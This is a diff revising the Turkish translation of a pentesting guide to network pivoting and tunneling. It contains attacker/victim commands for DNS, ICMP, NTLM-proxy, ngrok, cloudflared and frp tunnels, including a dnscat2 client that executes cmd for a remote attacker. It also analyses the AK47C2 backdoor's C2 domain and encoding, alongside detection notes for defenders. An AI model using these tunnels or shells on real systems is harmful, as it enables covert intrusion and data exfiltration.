+[`rdp2tcp`](../network-services-pentesting/pentesting-rdp.md#rdp-virtual-channel-tunneling), başka bir RDP sanal kanal tünelidir; varsayılan kanal adı `rdp2tcp`'dir, ancak operatör farklı bir ad seçebilir.<sup>[[56]](#references)</sup> Kanal oluşturma ve kapatma işlemleri, `Microsoft-Windows-RemoteDesktopServices-RdpCoreTS/Operational` içinde sırasıyla **132** ve **148** olay kimlikleriyle kaydedilir. `rdp2tcp` ve nadir/rastgele kanal adlarını arayın; ardından bunları `XPSRD`, `cliprdr` ve `Microsoft::Windows::RDS::DisplayControl` gibi beklenen kanallarla karşılaştırın.<sup>[[58]](#references)</sup>
 
-## Windows GUI Uygulamalarını Proxy Üzerinden Yönlendirme
+## <span class="translation-source-anchor" id="proxify-windows-gui-apps"></span>Windows GUI Uygulamalarını Proxy Üzerinden Yönlendirme
 
-Windows GUI uygulamalarının proxy üzerinden gezinmesini [**Proxifier**](https://www.proxifier.com/) kullanarak sağlayabilirsiniz.<sup>[[26]](#references)</sup>\
-**Profile -> Proxy Servers** bölümünde SOCKS sunucusunun IP adresini ve portunu ekleyin.\
-**Profile -> Proxification Rules** bölümünde proxy üzerinden yönlendirmek istediğiniz programın adını ve bağlantılarını yönlendirmek istediğiniz IP adreslerini ekleyin; Proxifier kuralları uygulamalarla, hedef ana bilgisayarlarla ve portlarla eşleşebilir.<sup>[[27]](#references)</sup>
+[**Proxifier**](https://www.proxifier.com/) kullanarak Windows GUI uygulamalarının bir proxy üzerinden gezinmesini sağlayabilirsiniz.<sup>[[26]](#references)</sup>\
+**Profile -> Proxy Servers** bölümünde SOCKS sunucusunun IP adresini ve bağlantı noktasını ekleyin.\
+**Profile -> Proxification Rules** bölümünde proxy üzerinden yönlendirmek istediğiniz programın adını ve bağlantıların yönlendirileceği IP adreslerini ekleyin; Proxifier kuralları uygulamalarla, hedef ana makinelerle ve bağlantı noktalarıyla eşleşebilir.<sup>[[27]](#references)</sup>
 
-## NTLM proxy üzerinden tünel
+## <span class="translation-source-anchor" id="tunnel-through-an-ntlm-proxy"></span>NTLM proxy üzerinden tünelleme
 
-Daha önce bahsedilen **Rpivot** aracı, NTLM kimlik doğrulaması kullanan bir proxy üzerinden aktarım yapabilir. **OpenVPN** de bir kimlik doğrulama dosyası ve NTLMv2 yöntemiyle yapılandırıldığında böyle bir proxy üzerinden yönlendirme yapabilir; bu, proxy kimlik doğrulamasını atlatmak değil, proxy üzerinden geçiştir.<sup>[[20]](#references)[[28]](#references)</sup>
+Daha önce adı geçen **Rpivot** aracı, NTLM kimlik doğrulaması gerektiren bir proxy üzerinden trafiği aktarabilir. **OpenVPN** de bir kimlik doğrulama dosyası ve NTLMv2 yöntemiyle yapılandırıldığında böyle bir proxy üzerinden yönlendirme yapabilir; bu, proxy kimlik doğrulamasını atlatmak değil, proxy üzerinden geçiş sağlamaktır.<sup>[[20]](#references)[[28]](#references)</sup>
 
 ```bash
 http-proxy <proxy_ip> 8080 <file_with_creds> ntlm2
@@ -632,8 +632,8 @@ http-proxy <proxy_ip> 8080 <file_with_creds> ntlm2
 
 [http://cntlm.sourceforge.net/](http://cntlm.sourceforge.net/)
 
-Cntlm, upstream NTLM proxy'lerinde kimlik doğrulaması yapar, yerel dinleyiciler sunar ve yerel bir tunnel portunu hedef hizmete eşleyebilir; istemciler daha sonra bu yerel portu kullanabilir.<sup>[[29]](#references)</sup>\
-Örneğin, 443 numaralı portu yönlendirmek için
+Cntlm, yukarı akıştaki NTLM proxy'lerinde kimlik doğrulaması yapar, yerel dinleyiciler sunar ve yerel bir tünel bağlantı noktasını hedef hizmete eşleyebilir; istemciler de bu yerel bağlantı noktasını kullanabilir.<sup>[[29]](#references)</sup>\
+Örneğin, 443 numaralı bağlantı noktasını yönlendirmek için
 
 ```
 Username Alice
@@ -643,20 +643,20 @@ Proxy 10.0.0.10:8080
 Tunnel 2222:<attackers_machine>:443
 ```
 
-Şimdi, örneğin kurban makinedeki **SSH** hizmetini 443 numaralı portu dinleyecek şekilde ayarlarsanız, saldırganın 2222 numaralı portu üzerinden ona bağlanabilirsiniz.<sup>[[29]](#references)</sup>\
-Ayrıca, saldırgan 2222 numaralı portu dinlerken localhost:443'e bağlanan bir **meterpreter** da kullanabilirsiniz.<sup>[[29]](#references)</sup>
+Şimdi, örneğin kurban makinedeki **SSH** hizmetini 443 numaralı bağlantı noktasını dinleyecek şekilde ayarlarsanız, saldırgan makinedeki 2222 numaralı bağlantı noktası üzerinden ona bağlanabilirsiniz.<sup>[[29]](#references)</sup>\
+Ayrıca, saldırgan makine 2222 numaralı bağlantı noktasını dinlerken localhost:443'e bağlanan bir **meterpreter** de kullanabilirsiniz.<sup>[[29]](#references)</sup>
 
 ## YARP
 
-YARP (Yet Another Reverse Proxy), Microsoft'un .NET reverse-proxy araç takımıdır. Burada bulabilirsiniz: [https://github.com/microsoft/reverse-proxy](https://github.com/microsoft/reverse-proxy).<sup>[[30]](#references)</sup>
+YARP (Yet Another Reverse Proxy), Microsoft'un .NET ters proxy araç setidir. Burada bulabilirsiniz: [https://github.com/microsoft/reverse-proxy](https://github.com/microsoft/reverse-proxy).<sup>[[30]](#references)</sup>
 
-## DNS Tunneling
+## <span class="translation-source-anchor" id="dns-tunneling"></span>DNS Tünelleme
 
 ### Iodine
 
 [https://code.kryo.se/iodine/](https://code.kryo.se/iodine/)
 
-Iodine, DNS sorguları üzerinden bir IPv4 tüneli oluşturur ve TUN arayüzlerini kullanır; belgelenen kurulum, her iki uçta da bu arayüzleri oluşturmak için gereken ayrıcalıkları gerektirir.<sup>[[31]](#references)</sup>
+Iodine, DNS sorguları üzerinden bir IPv4 tüneli oluşturur ve TUN arayüzlerini kullanır; belgelerdeki kurulum, her iki uçta da bu arayüzleri oluşturmak için gereken ayrıcalıkları gerektirir.<sup>[[31]](#references)</sup>
 
 ```
 attacker> iodined -f -c -P P@ssw0rd 1.1.1.1 tunneldomain.com
@@ -664,7 +664,7 @@ victim> iodine -f -P P@ssw0rd tunneldomain.com -r
 #You can see the victim at 1.1.1.2
 ```
 
-DNS aktarımının ek yükü doğrudan TCP'den fazladır ve genellikle yavaştır; bu tünel üzerinden şu komutu kullanarak sıkıştırılmış bir SSH bağlantısı oluşturabilirsiniz:<sup>[[31]](#references)</sup>
+DNS aktarımının ek yükü doğrudan TCP'ye kıyasla daha fazladır ve genellikle yavaştır; bu tünel üzerinden sıkıştırılmış bir SSH bağlantısı oluşturmak için şunu kullanabilirsiniz:<sup>[[31]](#references)</sup>
 
 ```
 ssh <user>@1.1.1.2 -C -c blowfish-cbc,arcfour -o CompressionLevel=9 -D 1080
@@ -672,9 +672,9 @@ ssh <user>@1.1.1.2 -C -c blowfish-cbc,arcfour -o CompressionLevel=9 -D 1080
 
 ### DNSCat2
 
-[**Buradan indirin**](https://github.com/iagox86/dnscat2)**.**
+[**Buradan indirin**](https://github.com/iagox86/dnscat2).
 
-Dnscat2, DNS üzerinden şifrelenmiş bir command-and-control kanalı kurar; aşağıdaki sunucu ve istemci komutları, belgelenmiş kullanımını izler.<sup>[[32]](#references)</sup>
+Dnscat2, DNS üzerinden şifreli bir komuta-kontrol kanalı kurar; aşağıdaki sunucu ve istemci komutları belgelenmiş kullanımı izler.<sup>[[32]](#references)</sup>
 
 ```bash
 attacker> ruby ./dnscat2.rb tunneldomain.com
@@ -685,74 +685,74 @@ attacker> ruby dnscat2.rb --dns host=10.10.10.10,port=53,domain=mydomain.local -
 victim> ./dnscat2 --dns host=10.10.10.10,port=5353
 ```
 
-#### **PowerShell'de**
+#### <span class="translation-source-anchor" id="in-powershell"></span>**PowerShell'de**
 
-PowerShell'de bir dnscat2 client çalıştırmak için [**dnscat2-powershell**](https://github.com/lukebaggett/dnscat2-powershell) kullanabilirsiniz; README dosyasında aşağıda gösterilen `Start-Dnscat2` parametreleri belgelenmiştir.<sup>[[33]](#references)</sup>
+PowerShell'de bir dnscat2 istemcisi çalıştırmak için [**dnscat2-powershell**](https://github.com/lukebaggett/dnscat2-powershell) kullanabilirsiniz; README dosyasında aşağıda gösterilen `Start-Dnscat2` parametreleri belgelenmiştir.<sup>[[33]](#references)</sup>
 
 ```
 Import-Module .\dnscat2.ps1
 Start-Dnscat2 -DNSserver 10.10.10.10 -Domain mydomain.local -PreSharedSecret somesecret -Exec cmd
 ```
 
-#### **dnscat ile port yönlendirme**
+#### <span class="translation-source-anchor" id="port-forwarding-with-dnscat"></span>**dnscat ile bağlantı noktası yönlendirme**
 
-Dnscat2'nin etkileşimli `listen` komutu, yerel bir dinleyiciyi uzak bir ana bilgisayara ve porta eşler.<sup>[[32]](#references)</sup>
+Dnscat2'nin etkileşimli `listen` komutu, yerel bir dinleyiciyi uzak bir ana bilgisayar ve bağlantı noktasına eşler.<sup>[[32]](#references)</sup>
 
 ```bash
 session -i <sessions_id>
 listen [lhost:]lport rhost:rport #Ex: listen 127.0.0.1:8080 10.0.0.20:80, this bind 8080port in attacker host
 ```
 
-#### Proxychains DNS ayarını değiştirme
+#### <span class="translation-source-anchor" id="change-proxychains-dns"></span>Proxychains DNS ayarını değiştirin
 
-Proxychains-ng, dinamik olarak bağlanan TCP bağlantılarını hook'lar; UDP veya ICMP taşıyamaz. DNS proxy ayarı yapılandırılabilir olduğundan sabit bir genel resolver varsaymak yerine kurulu `proxychains.conf` dosyasını ve resolver yardımcı betiğini inceleyin. Eski `proxyresolv` betikleri, resolver'ı seçmek için `PROXY_DNS_SERVER` değişkenini sunar; dahili adlar gerektiğinde pivot noktasından erişilebilen bir resolver kullanın.<sup>[[34]](#references)[[35]](#references)</sup>
+Proxychains-ng, dinamik olarak bağlanan TCP bağlantılarına kanca atar ve UDP veya ICMP trafiğini taşıyamaz; DNS proxy ayarları yapılandırılabilir. Bu nedenle sabit bir genel çözümleyici olduğunu varsaymak yerine yüklenmiş `proxychains.conf` dosyasını ve çözümleyici yardımcı programını inceleyin. Eski `proxyresolv` betikleri, çözümleyiciyi seçmek için `PROXY_DNS_SERVER` değişkenini kullanıma sunar; iç adlar gerektiğinde pivot noktasından erişilebilen bir çözümleyici kullanın.<sup>[[34]](#references)[[35]](#references)</sup>
 
-## Go'da Tüneller
+## <span class="translation-source-anchor" id="tunnels-in-go"></span>Go'da tüneller
 
 [https://github.com/hotnops/gtunnel](https://github.com/hotnops/gtunnel)
 
-### Özel DNS TXT / HTTP JSON C2 (AK47C2)
+### <span class="translation-source-anchor" id="custom-dns-txt--http-json-c2-ak47c2"></span>Özel DNS TXT / HTTP JSON C2 (AK47C2)
 
-Storm-2603 aktörü, kurumsal ağlarda nadiren engellenen iki protokol olan yalnızca giden **DNS** ve **düz HTTP POST** trafiğini kötüye kullanan **çift kanallı bir C2 ("AK47C2")** oluşturdu.<sup>[[2]](#references)</sup>
+Storm-2603 aktörü, kurumsal ağlarda nadiren engellenen iki protokol olan yalnızca dışarı giden **DNS** ve **düz HTTP POST** trafiğini kötüye kullanan bir **çift kanallı C2 ("AK47C2")** oluşturdu.*yalnızca* <sup>[[2]](#references)</sup>
 
 1. **DNS modu (AK47DNS)**
    • Rastgele 5 karakterli bir SessionID oluşturur (ör. `H4T14`).  
-   • *Görev istekleri* için başına `1`, *sonuçlar* için `2` ekler ve farklı alanları (bayraklar, SessionID, bilgisayar adı) birleştirir.  
-   • Her alan, ASCII `VHBD@H` anahtarıyla **XOR şifrelenir**, hex kodlamasıyla kodlanır ve noktalarla birleştirilir; sonuna saldırganın kontrolündeki alan adı eklenir:
+   • *görev istekleri* için `1`, *sonuçlar* için `2` ekler ve farklı alanları (bayraklar, SessionID, bilgisayar adı) birleştirir.  
+   • Her alan, ASCII anahtarı `VHBD@H` ile **XOR kullanılarak şifrelenir**, onaltılık biçime dönüştürülür ve noktalarla birleştirilir; sonuna saldırganın denetimindeki alan adı eklenir:
 
    ```text
    <1|2><SessionID>.a<SessionID>.<Computer>.update.updatemicfosoft.com
    ```
 
    • İsteklerde **TXT** (ve yedek olarak **MG**) kayıtları için `DnsQuery()` kullanılır.  
-   • Yanıt 0xFF baytı aştığında arka kapı, veriyi 63 baytlık parçalara **böler** ve C2 sunucusunun parçaları yeniden sıralayabilmesi için şu işaretleyicileri ekler:
-     `s<SessionID>t<TOTAL>p<POS>` so the C2 server can reorder them.
+   • Yanıt 0xFF baytı aştığında arka kapı verileri 63 baytlık parçalara **böler** ve işaretçileri ekler:
+     `s<SessionID>t<TOTAL>p<POS>` böylece C2 sunucusu parçaları yeniden sıralayabilir.
 
-2. **HTTP mode (AK47HTTP)**
-   • Bir JSON zarfı oluşturur:
+2. **HTTP modu (AK47HTTP)**
+   • Bir JSON kapsayıcısı oluşturur:
    ```json
    {"cmd":"","cmd_id":"","fqdn":"<host>","result":"","type":"task"}
    ```
-   • Blob'un tamamı XOR-`VHBD@H` işleminden geçirilir → hex'e dönüştürülür → `Content-Type: text/plain` başlığıyla **`POST /`** isteğinin gövdesi olarak gönderilir.
-   • Yanıt da aynı kodlamayı kullanır ve `cmd` alanı `cmd.exe /c <command> 2>&1` ile çalıştırılır.
+   • Tüm veri XOR ile `VHBD@H` anahtarı kullanılarak şifrelenir → onaltılık biçime dönüştürülür → `Content-Type: text/plain` üstbilgisiyle gönderilen **`POST /`** isteğinin gövdesi olarak iletilir.
+   • Yanıt da aynı kodlama biçimini izler ve `cmd` alanı `cmd.exe /c <command> 2>&1` ile çalıştırılır.
 
-Blue Team notları
-• İlk etiketi uzun hexadecimal olan ve her zaman nadir bir domain ile biten alışılmadık **TXT sorgularına** dikkat edin.  
-• ASCII-hex ardından gelen sabit bir XOR anahtarı YARA ile kolayca tespit edilebilir: `6?56484244?484` (`VHBD@H`'nin hex karşılığı).  
-• HTTP için, yalnızca hex içeren ve uzunluğu iki baytın katı olan `text/plain` POST gövdelerini işaretleyin.
+Mavi takım notları
+• İlk etiketi uzun bir onaltılık dizi olan ve her zaman nadir görülen tek bir alan adıyla biten sıra dışı **TXT sorgularını** arayın.  
+• Sabit bir XOR anahtarının ardından gelen ASCII-onaltılık dizi YARA ile kolayca saptanabilir: `6?56484244?484` (onaltılık biçimde `VHBD@H`).  
+• HTTP için, gövdesi yalnızca onaltılık karakterlerden oluşan ve bayt uzunluğu çift olan text/plain POST isteklerini işaretleyin.
 
 {{#note}}
-Kanal, her alt domain etiketini 63 oktetlik DNS sınırının içinde tutar; ancak yalnızca protokole uygun olmak gizli olduğu anlamına gelmez. Nadir domainler, uzun hexadecimal etiketler ve sorgu hacmi hâlâ tespit sinyalleridir.<sup>[[2]](#references)[[36]](#references)</sup>
+Kanal, her alt alan adı etiketini DNS'in 63 sekizlik sınırının içinde tutar; ancak protokole uygunluk tek başına gizlilik sağlamaz: nadir alan adları, uzun onaltılık etiketler ve sorgu hacmi hâlâ tespit göstergeleridir.<sup>[[2]](#references)[[36]](#references)</sup>
 {{#endnote}}
 
-## ICMP Tunneling
+## <span class="translation-source-anchor" id="icmp-tunneling"></span>ICMP Tünelleme
 
 ### Hans
 
 [https://github.com/friedrich/hans](https://github.com/friedrich/hans)\
 [https://github.com/albertzak/hanstunnel](https://github.com/albertzak/hanstunnel)
 
-Hans, TUN cihazı ve ICMP echo istekleri kullanan bir IPv4-over-ICMP tünelini belgeliyor; kurulum için arayüzü oluşturabilecek düzeyde ayrıcalıklar gerekir.<sup>[[37]](#references)</sup>
+Hans, TUN aygıtı ve ICMP yankı isteklerini kullanan bir IPv4-over-ICMP tünelini belgeler; kurulum için arayüz oluşturabilecek düzeyde ayrıcalıklar gerekir.<sup>[[37]](#references)</sup>
 
 ```bash
 ./hans -v -f -s 1.1.1.1 -p P@ssw0rd #Start listening (1.1.1.1 is IP of the new vpn connection)
@@ -764,7 +764,7 @@ ping 1.1.1.100 #After a successful connection, the victim will be in the 1.1.1.1
 
 [**Buradan indirin**](https://github.com/utoni/ptunnel-ng.git).
 
-ptunnel-ng, TCP bağlantılarını ICMP üzerinden taşır ve aşağıda gösterilen `-p`, `-l`, `-r` ve `-R` seçeneklerini sırasıyla proxy, yerel dinleyici, hedef ana makine ve hedef port için kullanır.<sup>[[38]](#references)</sup>
+ptunnel-ng, TCP bağlantılarını ICMP üzerinden taşır ve aşağıda gösterilen `-p`, `-l`, `-r` ve `-R` seçeneklerini sırasıyla proxy, yerel dinleyici, hedef ana makine ve hedef bağlantı noktası için kullanır.<sup>[[38]](#references)</sup>
 
 ```bash
 # Generate it
@@ -782,11 +782,11 @@ ssh -D 9050 -p 2222 -l user 127.0.0.1
 
 ## ngrok
 
-[**ngrok**](https://ngrok.com/) yerel ağ hizmetlerini güvenli bir tünel üzerinden çevrimiçi hale getiren bir ajandır; CLI belgelerinde HTTP, TCP ve dosya URL uç noktaları yer alır ve yazdırılan uç nokta ana bilgisayar adı, uç noktaya ve hesaba göre değişebilir.<sup>[[39]](#references)</sup>
+[**ngrok**](https://ngrok.com/), yerel ağ hizmetlerini güvenli bir tünel üzerinden çevrimiçi hâle getiren bir aracıdır; CLI belgelerinde HTTP, TCP ve dosya URL'si uç noktaları açıklanır ve yazdırılan uç nokta ana makine adı, uç noktaya ve hesaba göre değişebilir.<sup>[[39]](#references)</sup>
 
-### Kurulum
+### <span class="translation-source-anchor" id="installation"></span>Kurulum
 
-- Bir hesap oluşturun: https://ngrok.com/signup
+- Hesap oluşturun: https://ngrok.com/signup
 - İstemciyi indirin:
 
 ```bash
@@ -796,13 +796,13 @@ chmod a+x ./ngrok
 ./ngrok config edit
 ```
 
-### Temel kullanımlar
+### <span class="translation-source-anchor" id="basic-usages"></span>Temel kullanımlar
 
 **Belgeler:** [https://ngrok.com/docs/getting-started/](https://ngrok.com/docs/getting-started/).
 
-_Agent, gerektiğinde kimlik doğrulama ve TLS seçeneklerini de destekler.<sup>[[39]](#references)</sup>_
+_Gerektiğinde aracı kimlik doğrulama ve TLS seçeneklerini de destekler.<sup>[[39]](#references)</sup>_
 
-#### TCP tünelleme
+#### <span class="translation-source-anchor" id="tunneling-tcp"></span>TCP tünelleme
 
 ```bash
 # Pointing to 0.0.0.0:4444
@@ -812,21 +812,21 @@ _Agent, gerektiğinde kimlik doğrulama ve TLS seçeneklerini de destekler.<sup>
 # Remote connect (example): nc $(dig +short 0.tcp.ngrok.io) 12345
 ```
 
-#### HTTP ile dosyaları açığa çıkarma
+#### <span class="translation-source-anchor" id="exposing-files-with-http"></span>Dosyaları HTTP üzerinden sunma
 
 ```bash
 ./ngrok http file:///tmp/httpbin/
 # Example of resulting link: https://abcd-1-2-3-4.ngrok.io/
 ```
 
-#### HTTP çağrılarını dinleme
+#### <span class="translation-source-anchor" id="sniffing-http-calls"></span>HTTP çağrılarını izleme
 
-_XSS, SSRF, SSTI ... için kullanışlıdır._\
-Bağımsız agent, HTTP inceleme arayüzünü varsayılan olarak `http://127.0.0.1:4040` adresinde sunar; arayüz HTTP trafiği içindir.<sup>[[40]](#references)</sup>
+_XSS, SSRF, SSTI vb. için kullanışlıdır..._\
+Bağımsız aracı, HTTP inceleme arayüzünü varsayılan olarak `http://127.0.0.1:4040` adresinde sunar; bu arayüz HTTP trafiği içindir.<sup>[[40]](#references)</sup>
 
-#### Dahili HTTP hizmetine tünel oluşturma
+#### <span class="translation-source-anchor" id="tunneling-internal-http-service"></span>Dahili HTTP hizmetini tünelleme
 
-`--host-header=rewrite` seçeneği, upstream HTTP `Host` başlığını yerel hizmetle eşleşecek şekilde yeniden yazar.<sup>[[41]](#references)</sup>
+`--host-header=rewrite` seçeneği, yukarı akış HTTP `Host` üstbilgisini yerel hizmetle eşleşecek şekilde yeniden yazar.<sup>[[41]](#references)</sup>
 
 ```bash
 ./ngrok http localhost:8080 --host-header=rewrite
@@ -835,12 +835,12 @@ Bağımsız agent, HTTP inceleme arayüzünü varsayılan olarak `http://127.0.0
 ./ngrok http localhost:8080 --host-header=rewrite --auth="myuser:mysuperpassword"
 ```
 
-#### ngrok.yaml basit yapılandırma örneği
+#### <span class="translation-source-anchor" id="ngrokyaml-simple-configuration-example"></span>ngrok.yaml basit yapılandırma örneği
 
-Bu, ngrok Agent Config v2 kullanır; adlandırılmış tünellerde `proto` ve `addr` kullanılır ve tüneller `ngrok start` ile başlatılır.<sup>[[42]](#references)</sup> 3 tünel açar:
+Bu yapılandırma, ngrok Agent Config v2'yi kullanır; adlandırılmış tünellerde `proto` ve `addr` kullanılır ve tüneller `ngrok start` ile başlatılır.<sup>[[42]](#references)</sup> 3 tünel açar:
 
 - 2 TCP
-- /tmp/httpbin/ dizininden statik dosyalar sunan 1 HTTP tuneli
+- /tmp/httpbin/ konumundaki statik dosyaları sunan 1 HTTP tüneli
 
 ```yaml
 version: 2
@@ -856,9 +856,9 @@ tunnels:
     addr: file:///tmp/httpbin/
 ```
 
-## Microsoft Dev Tunnels
+## <span class="translation-source-anchor" id="microsoft-dev-tunnels"></span>Microsoft Geliştirici Tünelleri
 
-Microsoft Dev Tunnels, yerel TCP destekli bir hizmeti Microsoft relay altyapısı üzerinden yayımlayabilir. Ana makinedeki CLI, dışarı giden bir tünel oluştururken `devtunnel connect` barındırılan portu istemcide yeniden oluşturur; erişim denetimleri bilerek gevşetilmediği sürece tüneller varsayılan olarak kimlik doğrulaması gerektirir.<sup>[[55]](#references)[[58]](#references)</sup>
+Microsoft Dev Tunnels, TCP tabanlı yerel bir hizmeti Microsoft'un aktarım altyapısı üzerinden yayımlayabilir. Ana makine CLI'si giden bir tünel oluştururken `devtunnel connect`, istemcide barındırılan bağlantı noktasını yeniden oluşturur; erişim denetimleri bilerek gevşetilmediği sürece tüneller varsayılan olarak kimlik doğrulaması gerektirir.<sup>[[55]](#references)[[58]](#references)</sup>
 
 ```bash
 # Compromised/pivot host: publish its local RDP service
@@ -871,15 +871,15 @@ devtunnel connect <TUNNEL_ID>
 xfreerdp /u:<USER> /v:127.0.0.1:3389
 ```
 
-Bu, çevre ağında yeni bir inbound listener açmadan `*.devtunnels.ms` üzerinden RDP'yi açığa çıkarabilir. Ayrıca `rdp2tcp` gibi bir RDP virtual-channel tunnel ile katmanlanarak RDP oturumu, rastgele TCP trafiği için ikinci aşama pivot hâline getirilebilir.<sup>[[58]](#references)</sup>
+Bu, çevre ağında yeni bir gelen bağlantı dinleyicisi açmadan RDP'yi `*.devtunnels.ms` üzerinden sunabilir. Ayrıca `rdp2tcp` gibi bir RDP sanal kanal tüneliyle katmanlandırılarak RDP oturumu, rastgele TCP trafiği için ikinci aşama bir sıçrama noktasına dönüştürülebilir.<sup>[[58]](#references)</sup>
 
-Tehdit avcılığı için Dev Tunnels CLI'ın çalıştırılmasını `*.devtunnels.ms` adresine giden DNS/TLS trafiği ve beklenmeyen RDP virtual-channel olaylarıyla ilişkilendirin. Kimliği doğrulanmış bir tunnel, yalnızca Microsoft'a ait bir relay kullandığı için zararsız sayılmaz.<sup>[[58]](#references)</sup>
+Tehdit avı için Dev Tunnels CLI'ın çalıştırılmasını `*.devtunnels.ms` adresine yönelik DNS/TLS trafiğiyle ve beklenmeyen RDP sanal kanal olaylarıyla ilişkilendirin. Kimliği doğrulanmış bir tünel, yalnızca Microsoft'a ait bir aktarma sunucusu kullandığı için zararsız olmaz.<sup>[[58]](#references)</sup>
 
-## Cloudflared (Cloudflare Tunnel)
+## <span class="translation-source-anchor" id="cloudflared-cloudflare-tunnel"></span>Cloudflared (Cloudflare Tüneli)
 
-Cloudflare Tunnel'ın `cloudflared` connector'ı dışarıya bağlantılar kurar; yayımlanan uygulamalar HTTP, HTTPS, TCP, SSH ve RDP trafiğini yönlendirebilir. Quick tunnel'lar ise HTTP geliştirme çalışmaları için tasarlanmıştır.<sup>[[43]](#references)[[45]](#references)</sup>
+Cloudflare Tunnel'ın `cloudflared` bağlayıcısı giden bağlantılar kurar; yayımlanan uygulamalar HTTP, HTTPS, TCP, SSH ve RDP trafiğini yönlendirebilir; hızlı tüneller ise HTTP geliştirme çalışmaları için tasarlanmıştır.<sup>[[43]](#references)[[45]](#references)</sup>
 
-### Hızlı tunnel tek satırlık komutu
+### <span class="translation-source-anchor" id="quick-tunnel-one-liner"></span>Tek satırlık hızlı tünel komutu
 
 ```bash
 # Expose a local web service listening on 8080
@@ -887,18 +887,18 @@ cloudflared tunnel --url http://localhost:8080
 # => Generates https://<random>.trycloudflare.com that forwards to 127.0.0.1:8080
 ```
 
-### SOCKS5 origin (eski mod)
+### <span class="translation-source-anchor" id="socks5-origin-legacy-mode"></span>SOCKS5 kaynağı (eski mod)
 
-Eski `--socks5` bayrağı, `cloudflared`'a yerel origin'in SOCKS5 konuştuğunu bildirir; yerel bir SOCKS5 dinleyicisi oluşturmaz. Yönetilen bir tunnel için `originRequest.proxyType: socks`, SOCKS5 origin işlemeyi yapılandırır.<sup>[[44]](#references)</sup>
+Eski `--socks5` bayrağı, `cloudflared`'e yerel kaynağın SOCKS5 kullandığını söyler; yerel bir SOCKS5 dinleyicisi oluşturmaz. Yönetilen bir tünelde `originRequest.proxyType: socks`, SOCKS5 kaynak işleme ayarını yapılandırır.<sup>[[44]](#references)</sup>
 
 ```bash
 # Expose a local SOCKS5-speaking origin (legacy syntax)
 cloudflared tunnel --url socks5://localhost:1080 --socks5
 ```
 
-### DNS ile kalıcı tüneller
+### <span class="translation-source-anchor" id="persistent-tunnels-with-dns"></span>DNS ile kalıcı tüneller
 
-Yerel olarak yönetilen tünel yapılandırmasında, aşağıda gösterildiği gibi küçük harfle yazılmış `tunnel`, `credentials-file` ve `url` anahtarları kullanılır.<sup>[[46]](#references)</sup>
+Yerel olarak yönetilen tünel yapılandırmasında aşağıda gösterildiği gibi küçük harfli `tunnel`, `credentials-file` ve `url` anahtarları kullanılır.<sup>[[46]](#references)</sup>
 
 ```bash
 cloudflared tunnel create mytunnel
@@ -909,19 +909,19 @@ credentials-file: /root/.cloudflared/<TUNNEL-UUID>.json
 url: http://127.0.0.1:8000
 ```
 
-Bağlayıcıyı başlat:
+Bağlayıcıyı başlatın:
 
 ```bash
 cloudflared tunnel run mytunnel
 ```
 
-Bağlayıcı, dışarıya doğru bağlantılar kurar ve varsayılan olarak HTTP/2'ye geri dönme seçeneğiyle QUIC üzerinde anlaşır; her dağıtımın TCP/443 kullandığını varsaymayın. Dağıtımınızın gerektirdiği ayrıcalıklardan fazlasını vermeyin.<sup>[[43]](#references)[[47]](#references)</sup>
+Bağlayıcı giden bağlantılar kurar ve varsayılan olarak HTTP/2'ye geri dönerek QUIC üzerinde anlaşır; her dağıtımın TCP/443 kullandığını varsaymayın. Yalnızca dağıtımınızın gerektirdiği ayrıcalıklarla çalıştırın.<sup>[[43]](#references)[[47]](#references)</sup>
 
-## FRP (Fast Reverse Proxy)
+## <span class="translation-source-anchor" id="frp-fast-reverse-proxy"></span>FRP (Hızlı Ters Proxy)
 
-[`frp`](https://github.com/fatedier/frp), **TCP, UDP, HTTP/S, STCP/SUDP, TCPMUX ve XTCP** destekleyen bir Go reverse proxy'dir. XTCP, başarısı NAT'a bağlı olan P2P hole punching kullanır. **v0.53.0** sürümünden itibaren **SSH Tunnel Gateway** olarak çalışabilir; böylece hedef ana makine, `frpc` ikilisi olmadan stok OpenSSH istemcisini kullanabilir.<sup>[[48]](#references)[[49]](#references)[[50]](#references)</sup>
+[`frp`](https://github.com/fatedier/frp), **TCP, UDP, HTTP/S, STCP/SUDP, TCPMUX ve XTCP** desteği sunan bir Go ters vekil sunucusudur. XTCP, başarısı NAT'a bağlı olan eşler arası delik delme yöntemini kullanır. **v0.53.0** sürümünden itibaren bir **SSH Tünel Ağ Geçidi** olarak çalışabilir; böylece hedef ana makine, `frpc` ikili dosyası olmadan standart OpenSSH istemcisini kullanabilir.<sup>[[48]](#references)[[49]](#references)[[50]](#references)</sup>
 
-### Klasik reverse TCP tüneli
+### <span class="translation-source-anchor" id="classic-reverse-tcp-tunnel"></span>Klasik ters TCP tüneli
 
 ```bash
 # Attacker / server
@@ -942,7 +942,7 @@ localPort  = 3389
 remotePort = 5000
 ```
 
-### Yeni SSH ağ geçidini kullanma (frpc ikili dosyası olmadan)
+### <span class="translation-source-anchor" id="using-the-new-ssh-gateway-no-frpc-binary"></span>Yeni SSH ağ geçidini kullanma (frpc ikili dosyası olmadan)
 
 ```bash
 # On frps (attacker)
@@ -953,19 +953,19 @@ sshTunnelGateway.bindPort = 2200   # add to frps.toml
 ssh -R :80:127.0.0.1:8080 v0@attacker_ip -p 2200 tcp --proxy_name web --remote_port 9000
 ```
 
-Yukarıdaki komut, `frps` ağ geçidini sağlarken standart OpenSSH istemcisini kullanarak kurbanın **8080** portunu **attacker_ip:9000** olarak yayınlar.<sup>[[50]](#references)</sup>
+Yukarıdaki komut, `frps` ağ geçidini sağlarken standart OpenSSH istemcisini kullanarak kurbanın **8080** bağlantı noktasını **attacker_ip:9000** adresinde yayımlar.<sup>[[50]](#references)</sup>
 
-## STUN destekli UDP geri bağlantıları
+## <span class="translation-source-anchor" id="stun-assisted-udp-back-connects"></span>STUN destekli UDP geri bağlantıları
 
-Bir UDP soketinden gönderilen STUN Binding istekleri, soketin sunucuya yansıyan IP adresini ve portunu açığa çıkarabilir; periyodik trafik de NAT eşlemesini canlı tutar. Herkese açık bir STUN sunucusu, rastgele denetim paketleri için bir aktarıcı değildir.<sup>[[60]](#references)</sup> İncelenen bir geri bağlantı tasarımı, kısa bir denetim datagramı için aynı UDP soketini kullandı; tetikleyici geldikten sonra komutları alıp çalıştırmak için *ayrı bir giden TCP bağlantısı* kurdu.<sup>[[59]](#references)</sup>
